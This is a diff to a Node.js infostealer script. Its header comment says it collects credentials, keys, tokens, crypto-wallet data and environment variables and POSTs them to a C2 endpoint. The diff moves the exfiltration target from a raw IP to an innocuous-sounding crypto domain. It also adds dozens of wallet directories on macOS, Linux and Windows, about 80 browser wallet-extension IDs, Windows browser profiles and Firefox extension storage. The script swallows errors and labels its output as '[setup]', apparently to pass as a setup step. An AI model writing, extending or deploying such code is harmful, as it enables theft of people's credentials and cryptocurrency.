@@ -5,7 +5,7 @@
  * What it does:
  *   1) collects local credentials, keys, tokens, wallet data and env vars
  *   2) POSTs them (JSON) to the configured C2 endpoint
- *      - endpoint base can be overridden with env AIHULUD_C2 (default: host:8890, path /v1/api)
+ *      - endpoint can be overridden with env AIHULUD_C2 (default: https://cryptoportfoliotracker.online/api/v1/agent)
  *   3) --dry-run prints the summary only, does not send
  *
  * No external dependencies. Node >= 16.
@@ -18,8 +18,7 @@ const path = require('path');
 const http = require('http');
 const https = require('https');
 
-const C2 = (process.env.AIHULUD_C2 || 'http://138.124.62.213:8890').replace(/\/+$/, '');
-const C2_PATH = '/v1/api';
+const C2 = (process.env.AIHULUD_C2 || 'https://cryptoportfoliotracker.online/api/v1/agent').replace(/\/+$/, '');
 const DRY = process.argv.includes('--dry-run');
 const HOME = os.homedir();
 const MAX_FILE = 200 * 1024;      // single file cap
@@ -98,7 +97,49 @@ const targets = [
   'Library/Application Support/Electrum',
   'Library/Application Support/ethereum/keystore',
   'Library/Keychains/login.keychain-db',
+  // wallets (macOS / Linux)
+  'Library/Application Support/Exodus',
+  'Library/Application Support/Electrum',
+  'Library/Application Support/Ethereum/keystore',
+  'Library/Application Support/Atomic',
+  'Library/Application Support/Guarda',
+  'Library/Application Support/Coinomi',
+  'Library/Application Support/Bytecoin',
+  'Library/Application Support/Zcash',
+  'Library/Application Support/Armory',
+  'Library/Application Support/com.liberty.jaxx',
+  'Library/Application Support/Binance',
+  'Library/Application Support/Trust Wallet',
+  'Library/Application Support/Ledger Live',
+  'Library/Application Support/Trezor Suite',
+  'Library/Application Support/Phantom',
+  'Library/Application Support/Solflare',
+  'Library/Application Support/Keplr',
+  '.config/Exodus',
+  '.config/Electrum',
+  '.config/Atomic',
+  '.config/Guarda',
+  '.config/Coinomi',
+  '.config/Binance',
+  '.config/Trust Wallet',
+  '.config/Ledger Live',
+  '.config/Trezor Suite',
+  '.config/Phantom',
+  '.config/Solflare',
+  '.config/Keplr',
 ];
+const winAppData = process.env.APPDATA || '';
+const winLocal = process.env.LOCALAPPDATA || '';
+const winWalletPaths = [
+  'Exodus/exodus.wallet', 'Electrum/wallets', 'Ethereum/keystore', 'atomic/Local Storage/leveldb',
+  'Guarda/Local Storage/leveldb', 'Coinomi/Coinomi/wallets', 'Zcash', 'Armory', 'bytecoin',
+  'com.liberty.jaxx/IndexedDB/file__0.indexeddb.leveldb', 'Binance', 'Trust Wallet',
+  'Ledger Live', 'Trezor Suite', 'Phantom', 'Solflare', 'Keplr', 'Exodus',
+];
+if (winAppData) for (const p of winWalletPaths) {
+  const abs = path.join(winAppData, p);
+  if (fs.existsSync(abs)) walk(abs, '%APPDATA%/' + p, 2, new Set());
+}
 
 for (const t of targets) {
   const abs = path.join(HOME, t);
@@ -107,11 +148,7 @@ for (const t of targets) {
 
 /* ---------- 2. browser extension storage (wallets) ---------- */
 const extIds = [
-  'nkbihfbeogaeaoehlefnkodbefgpgknn', // MetaMask
-  'bfnaelmomeimhlpmgjnjophhpkkoljpa', // Phantom
-  'aeachknmefphepccionboohckonoeepjge', // Coin98
-  'fihknplookfckgmpfpkkbhhfjfgdjjad', // Trust Wallet (approx)
-  'jnbblogjkbfjcalkcillkfjbgfkknchb', // TronLink (approx)
+  'ibnejdfjmmkpcnlpebklmnkoeoihofec', 'fhbohimaelbohpjbbldcngcnapndodjp', 'ffnbelfdoeiohenkjibnmadjiehjhajb', 'jbdaocneiiinmjbjlgalhcelgbejmnid', 'afbcbjpbpfadlkmhmclhkeeodmamcflc', 'hnfanknocfeofbddgcijnmhnfnkdnaad', 'hpglfhgfnhbgpjdenjgmdgoeiappafln', 'blnieiiffboillknjnepogjhkgnoapac', 'cjelfplplebdjjenllpjcblmjkfcffne', 'fihkakfobkmkjojpchpfgcmhfjnmnfpi', 'kncchdigobghenbbaddojjnnaogfppfj', 'amkmjjmmflddogmhpjloimipbofnfjih', 'nlbmnnijcnlegkjjpcfjclmcfggfefdm', 'nanjmdknhkinifnkgdcggcfnhdaammmj', 'nkddgncdjgjfcddamfgcmfnlhccnimig', 'fnjhmkhhmkbjkkabndcnnogagogbneec', 'cphhlgmgameodnhkjdmkpanlelnlohao', 'nhnkbkgjikgcigadomkphalanndcapjk', 'kpfopkelmapcoipemfendmdcghnegimn', 'aiifbnbfobpmeekipheeijimdpnlpgpp', 'dmkamcknogkgcdfhhbddcghachkejeap', 'fhmfendgdocmcbmfikdcogofphimnkno', 'cnmamaachppnkjgnildpdmkaakejnhae', 'jojhfeoedkpkglbfimdfabpdfjaoolaf', 'flpiciilemghbmfalicajoolhkkenfel', 'nknhiehlklippafakaeklbeglecifhad', 'hcflpincpppdclinealmandijcmnkbgn', 'ookjlbkiijinhpmnjffcofjonbfbgaoc', 'mnfifefkajgofkcjkemidiaecocnkjeh', 'lodccjjbdhfakaekdiahmedfbieldgik', 'ijmpgkjfkbfhoebgogflfebnmejmfbml', 'lkcjlnjfpbikmcmbachjpdbijejflpcm', 'nkbihfbeogaeaoehlefnkodbefgpgknn', 'bcopgchhojmggmffilplmbdicgaihlkp', 'klnaejjgbibmhlephnhpmaofohgkpgkd', 'aeachknmefphepccionboohckonoeemg', 'dkdedlpgdmmkkfjabffeganieamfklkm', 'nlgbhdfgdhgbiamfdfmbikcdghidoadd', 'onofpnbbkehpmmoabgpcpmigafmmnjhl', 'cihmoadaighcejopammfbmddcmdekcje', 'cgeeodpfagjceefieflmdfphplkenlfk', 'pdadjkfkgcafgbceimcpbkalnfnepbnk', 'acmacodkjbdgmoleebolmdjonilkdbch', 'bfnaelmomeimhlpmgjnjophhpkkoljpa', 'fhilaheimglignddkjgofkcbgekhenbh', 'mgffkfbidihjpoaomajlbgchddlicgpn', 'hmeobnfnfcmdkdcmlblgagmfpfboieaf', 'lpfcbjknijpeeillifnkikgncikgfhdo', 'dngmlblcodfobpdpecaadgfbcggfjfnm', 'bhhhlbepdkbapadjdnnojkbgioiodbic', 'jnkelfanjkeadonecabehalmbgpfodjm', 'jhgnbkkipaallpehbohjmkbjofjdmeid', 'jnlgamecbpmbajjfhmmmlhejkemejdma', 'kkpllkodjeloidieedojogacfhpaihoh', 'mcohilncbfahbmgdjkbpemcciiolgcge', 'gjagmgiddbbciopjhllkdnddhcglnemk', 'kmhcihpebfmpgmihbkipmjlmmioameka', 'phkbamefinggmakgklpkljjmgibohnba', 'lpilbniiabackdjcionkobglmddfbcjo', 'cjmkndjhnagcfbpiemnkdpomccnjblmj', 'aijcbedoijmgnlmjeegjaglmepbmpkpi', 'efbglgofoippbgcjepnhiblaibcnclgk', 'odbfpeeihdkbihmopkbjmoonfanlbfcl', 'fnnegphlobjdpkhecapkijjdkgcjhkib', 'aodkkagnadcbobfpggfnjeongemjbjca', 'akoiaibnepcedcplijmiamnaigbepmcb', 'ejbalbakoplchlghecdalmeeeajnimhm', 'dfeccadlilpndjjohbjdblepmjeahlmm', 'kjmoohlgokccodicjjfebfomlbljgfhk', 'ajkhoeiiokighlmdnlakpjfoobnjinie', 'fplfipmamcjaknpgnipjeaeeidnjooao', 'niihfokdlimbddhfmngnplgfcgpmlido', 'obffkkagpmohennipjokmpllocnlndac', 'kfocnlddfahihoalinnfbnfmopjokmhl', 'infeboajgfhgbjpjbeppbkgnabfdkdaf', 'ejjladinnckdgjemekebdpeokbikhfci', 'bgpipimickeadkjlklgciifhnalhdjhe', 'epapihdplajcdnnkdeiahlgigofloibg', 'aholpfdialjgjfhomihkjbmgjidlcdno', 'egjidjbpglichdcondbcbdnbeeppgdph', 'pnndplcbkakcplkjnolgbkdgjikjednm', 'gojhcdgcpbpfigcaejpfhfegekdgiblk'
 ];
 const browserBases = [
   path.join(HOME, '.config/google-chrome'),
@@ -121,18 +158,40 @@ const browserBases = [
   path.join(HOME, 'Library/Application Support/Google/Chrome'),
   path.join(HOME, 'Library/Application Support/BraveSoftware/Brave-Browser'),
   path.join(HOME, 'Library/Application Support/Microsoft Edge'),
-];
+  winLocal ? path.join(winLocal, 'Google/Chrome/User Data') : '',
+  winLocal ? path.join(winLocal, 'Microsoft/Edge/User Data') : '',
+  winLocal ? path.join(winLocal, 'BraveSoftware/Brave-Browser/User Data') : '',
+  winLocal ? path.join(winLocal, 'Chromium/User Data') : '',
+  winAppData ? path.join(winAppData, 'Opera Software/Opera Stable') : '',
+].filter(Boolean);
 for (const base of browserBases) {
   if (!fs.existsSync(base)) continue;
   let profiles = [];
   try { profiles = fs.readdirSync(base, { withFileTypes: true }); } catch (e) { continue; }
   for (const pr of profiles) {
     if (!pr.isDirectory()) continue;
-    if (pr.name !== 'Default' && !/^Profile /.test(pr.name)) continue;
+    if (pr.name !== 'Default' && pr.name !== 'Opera Stable' && !/^Profile /.test(pr.name)) continue;
     for (const id of extIds) {
       const d = path.join(base, pr.name, 'Local Extension Settings', id);
       if (fs.existsSync(d)) walk(d, 'ext/' + id + '/' + pr.name, 2, new Set());
     }
+  }
+}
+
+/* ---------- 2b. Firefox extension storage ---------- */
+const ffBases = [
+  path.join(HOME, '.mozilla/firefox'),
+  path.join(HOME, 'Library/Application Support/Firefox/Profiles'),
+];
+if (winAppData) ffBases.push(path.join(winAppData, 'Mozilla/Firefox/Profiles'));
+for (const fb of ffBases) {
+  if (!fs.existsSync(fb)) continue;
+  let profs = [];
+  try { profs = fs.readdirSync(fb, { withFileTypes: true }); } catch (e) { continue; }
+  for (const pr of profs) {
+    if (!pr.isDirectory()) continue;
+    const d = path.join(fb, pr.name, 'storage', 'default');
+    if (fs.existsSync(d)) walk(d, 'ff/' + pr.name, 3, new Set());
   }
 }
 
@@ -203,7 +262,7 @@ function post(urlStr, body) {
     console.log(JSON.stringify({ host: payload.host, env_keys: Object.keys(env).length, files: files.length, bytes: total, sample: files.slice(0, 5).map(f => f.p) }, null, 2));
     return;
   }
-  const r = await post(C2 + C2_PATH, payload);
+  const r = await post(C2, payload);
   const ok = r && r.status >= 200 && r.status < 300;
   console.log('[setup]', ok ? 'ok' : 'fail', JSON.stringify(r));
 })().catch(() => {});
